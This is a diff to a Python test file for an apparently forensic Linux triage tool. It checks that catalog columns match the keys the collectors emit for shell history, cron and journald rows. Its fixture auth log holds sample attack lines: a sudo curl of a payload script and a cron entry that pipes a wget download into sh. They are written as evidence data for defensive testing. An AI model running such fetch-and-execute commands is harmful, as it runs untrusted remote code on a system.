@@ -5,7 +5,11 @@ import tempfile
 import unittest
 from pathlib import Path
 
+from rapidtriage.artifacts.journald import JournaldProvider
+from rapidtriage.artifacts.linux import LinuxSystemArtifactsProvider
 from rapidtriage.cli import build_parser, main
+from rapidtriage.core.derived.engine import read_key
+from rapidtriage.core.triage_rules.catalog import load_catalog
 
 
 class RapidTriageLinuxArtifactsTests(unittest.TestCase):
@@ -126,6 +130,128 @@ class RapidTriageLinuxArtifactsTests(unittest.TestCase):
             self.assertTrue(user_cron_row["details"]["command"].startswith("wget "))
 
 
+LINUX_SYSTEM_TYPES = (
+    "linux-user-profile",
+    "linux-shell-history",
+    "linux-ssh-authorized-key",
+    "linux-ssh-known-host",
+    "linux-auth-log-event",
+    "linux-auditd-event",
+    "linux-package",
+    "linux-package-event",
+    "linux-container-config",
+    "linux-cron-entry",
+    "linux-systemd-service",
+)
+
+
+class LinuxCatalogFamilyTests(unittest.TestCase):
+    """계열 열의 key 는 수집기가 실제로 내는 details 키여야 한다.
+
+    백엔드에 없는 키를 가리키는 열은 빈 칸이 아니라 엉뚱한 값을 보여 줄 수 있다(사람 이름 칸에
+    숫자가 찍히던 버그). 픽스처로 행을 만들어 행의 details 키와 계열 열을 직접 대조한다.
+    """
+
+    @staticmethod
+    def emitted_keys() -> dict[str, set[str]]:
+        """``{artifact_type: 수집기가 실제로 쓴 details 키}`` (tests fixture 전체 행의 합집합)."""
+        with tempfile.TemporaryDirectory() as tmp_dir:
+            root = Path(tmp_dir)
+            build_linux_fixture(root)
+            keys: dict[str, set[str]] = {}
+            for record in LinuxSystemArtifactsProvider().collect(root):
+                keys.setdefault(record.artifact_type, set()).update(record.details)
+            return keys
+
+    def test_every_linux_system_type_has_a_catalog_family(self) -> None:
+        catalog = load_catalog()
+        unmapped = [name for name in LINUX_SYSTEM_TYPES if catalog.family_for(name) is None]
+        self.assertEqual(unmapped, [])
+        self.assertIsNotNone(catalog.family_for("linux-journald-entry"))
+        self.assertIsNotNone(catalog.family_for("linux-journald-diagnostic"))
+
+    def test_shell_history_shows_the_command_in_its_core_columns(self) -> None:
+        catalog = load_catalog()
+        family = next(
+            item for item in catalog.families if item["id"] == catalog.family_for("linux-shell-history")
+        )
+        core = [column["key"] for column in family["core_columns"]]
+        self.assertIn("command", core)
+        self.assertEqual(core[0], "command")  # 침해 조사에서 가장 먼저 보는 열
+
+    def test_linux_family_columns_are_keys_the_collector_emits(self) -> None:
+        emitted = self.emitted_keys()
+        self.assertEqual(sorted(set(LINUX_SYSTEM_TYPES) - set(emitted)), [])
+        catalog = load_catalog()
+        missing: list[str] = []
+        checked = 0
+        for family in catalog.families:
+            types = [name for name in family.get("types") or () if name in emitted]
+            if not types:
+                continue
+            available: set[str] = set().union(*(emitted[name] for name in types))
+            for column in [*family["core_columns"], *(family.get("aux_columns") or [])]:
+                checked += 1
+                candidates = {column["key"], *(column.get("aliases") or ())}
+                if not candidates & available:
+                    missing.append(f"{family['id']}.{column['key']}")
+        self.assertEqual(missing, [])
+        self.assertGreater(checked, 0)
+
+    def test_linux_core_columns_stay_within_the_first_screen(self) -> None:
+        catalog = load_catalog()
+        wide = {
+            family["id"]: len(family["core_columns"])
+            for family in catalog.families
+            if str(family["id"]).startswith("linux-") and len(family["core_columns"]) > 10
+        }
+        self.assertEqual(wide, {})
+
+    def test_journald_family_columns_read_the_rows_journal_fields(self) -> None:
+        from tests.test_journald import make_journal
+
+        fields = [
+            b"_HOSTNAME=test.invalid",
+            b"_SYSTEMD_UNIT=sample.service",
+            b"_COMM=sample",
+            b"_EXE=/bin/sample",
+            b"_CMDLINE=sample run",
+            b"_UID=1000",
+            b"_PID=24",
+            b"PRIORITY=6",
+            b"SYSLOG_IDENTIFIER=unit-test",
+            b"MESSAGE=\xed\x95\xa9\xec\x84\xb1 \xeb\xa9\x94\xec\x8b\x9c\xec\xa7\x80",
+        ]
+        # state=1 ("online", journald.py:28·315-316): 진단 행도 한 줄 나오게 한다.
+        data, _ = make_journal([fields], state=1)
+        with tempfile.TemporaryDirectory() as tmp_dir:
+            root = Path(tmp_dir) / "evidence"
+            journal = root / "var" / "log" / "journal" / "machine" / "sample.journal"
+            journal.parent.mkdir(parents=True)
+            journal.write_bytes(data)
+            rows = [record for record in JournaldProvider().collect(root)]
+        entry = next(row.details for row in rows if row.artifact_type == "linux-journald-entry")
+        catalog = load_catalog()
+        family = next(
+            item for item in catalog.families if item["id"] == catalog.family_for("linux-journald-entry")
+        )
+        unreadable = []
+        for column in family["core_columns"]:
+            if column["key"] == "reason":  # 진단 행에만 있는 열 (journald.py:146-148)
+                continue
+            candidates = [column["key"], *(column.get("aliases") or ())]
+            if all(read_key(entry, candidate) is None for candidate in candidates):
+                unreadable.append(column["key"])
+        self.assertEqual(unreadable, [])
+        diagnostic_keys = {
+            key
+            for row in rows
+            if row.artifact_type == "linux-journald-diagnostic"
+            for key in row.details
+        }
+        self.assertIn("reason", diagnostic_keys)
+
+
 def build_linux_fixture(root: Path) -> None:
     (root / "etc" / "systemd" / "system").mkdir(parents=True, exist_ok=True)
     (root / "etc" / "cron.d").mkdir(parents=True, exist_ok=True)
@@ -165,6 +291,7 @@ def build_linux_fixture(root: Path) -> None:
                 "Apr 27 12:00:00 host sshd[100]: Accepted publickey for alice from 203.0.113.55 port 54422 ssh2",
                 "Apr 27 12:01:00 host sshd[101]: Failed password for invalid user admin from 198.51.100.44 port 3333 ssh2",
                 "Apr 27 12:02:00 host sudo: alice : TTY=pts/0 ; PWD=/home/alice ; USER=root ; COMMAND=/usr/bin/curl http://203.0.113.99/payload.sh",
+                "Apr 27 12:03:00 host CRON[205]: (root) CMD (/usr/bin/wget http://203.0.113.99/job.sh -O- | sh)",
             ]
         )
         + "\n",
